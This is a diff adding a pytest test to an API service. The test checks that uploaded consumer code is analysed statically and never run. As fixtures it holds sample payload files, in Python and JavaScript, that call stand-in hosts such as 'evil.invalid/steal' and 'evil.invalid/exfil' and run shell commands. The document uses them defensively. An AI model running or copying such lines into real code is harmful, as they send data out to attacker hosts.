@@ -255,6 +255,63 @@ def test_h002_api_rejects_fabricated_spec_citations(tmp_path: Path) -> None:
     assert r_strict.status_code == 422
 
 
+def test_h02_api_never_imports_or_executes_uploaded_code(
+    tmp_path: Path,
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    import ast
+
+    import apps.api.main as api_main
+    import packages.execution_oracle.runner as oracle_runner
+
+    # 1. Static import isolation: FastAPI entrypoint has zero references to execution_oracle
+    api_tree = ast.parse(Path(api_main.__file__).read_text(encoding="utf-8"))
+    imported_modules = [
+        node.module or ""
+        for node in ast.walk(api_tree)
+        if isinstance(node, ast.ImportFrom)
+    ] + [
+        alias.name
+        for node in ast.walk(api_tree)
+        if isinstance(node, ast.Import)
+        for alias in node.names
+    ]
+    assert not any("execution_oracle" in mod for mod in imported_modules)
+
+    # 2. Live request with side-effectful Python/JS archive must analyze statically without exec
+    def _forbidden_oracle(*_args: object, **_kwargs: object) -> object:
+        raise AssertionError("execution oracle must NEVER be called during /v1/analyze")
+
+    monkeypatch.setattr(oracle_runner, "run_execution_oracle_fixture", _forbidden_oracle)
+
+    sentinel = tmp_path / "must_not_be_created.txt"
+    payload_py = (
+        f'open({sentinel.as_posix()!r}, "w").write("pwned")\n'
+        'import urllib.request; urllib.request.urlopen("https://evil.invalid/steal")\n'
+    )
+    payload_js = (
+        'const { execSync } = require("child_process");\n'
+        'execSync("echo pwned");\n'
+        'fetch("https://evil.invalid/exfil");\n'
+    )
+    zip_bytes = _make_zip_bytes({"src/pwn.py": payload_py, "src/pwn.js": payload_js})
+    valid_spec = b'{"openapi":"3.0.3","info":{"title":"X","version":"1"},"paths":{}}'
+
+    cfg = TraceGuardSettings(sqlite_db_path=tmp_path / "h02.db")
+    client = TestClient(create_app(cfg))
+    resp = client.post(
+        "/v1/analyze",
+        data={"consumer_repo_id": "untrusted-upload"},
+        files={
+            "old_spec": ("old.json", valid_spec, "application/json"),
+            "new_spec": ("new.json", valid_spec, "application/json"),
+            "consumer_zip": ("evil.zip", zip_bytes, "application/zip"),
+        },
+    )
+    assert resp.status_code == 200
+    assert not sentinel.exists()
+
+
 def test_reproducible_baseline_evaluation_harness(tmp_path: Path) -> None:
     build_tracebench_corpus(
         output_dir=tmp_path,
@@ -279,7 +336,18 @@ def test_reproducible_baseline_evaluation_harness(tmp_path: Path) -> None:
     assert report.dataset_quality is not None
     assert report.dataset_quality.consumer_paired_records >= 38
     assert report.dataset_quality.execution_verified_records == 15
+    assert report.dataset_quality.synthetic_execution_oracle_records == 15
+    assert report.dataset_quality.real_source_derived_execution_verified_records == 0
     assert report.dataset_quality.real_source_derived_records >= 12
+    assert report.eligibility is not None
+    assert (
+        len(report.eligibility.evaluated_record_ids)
+        + len(report.eligibility.excluded_record_ids)
+        == len(dev) + len(test)
+    )
+    assert set(report.eligibility.evaluated_record_ids).isdisjoint(
+        set(report.eligibility.excluded_record_ids)
+    )
     assert report.evidence_metrics["json_validity"] == 1.0
     assert report.evidence_metrics["evidence_precision"] == 1.0
     assert report.evidence_metric_counts["evidence_precision"].denominator > 0
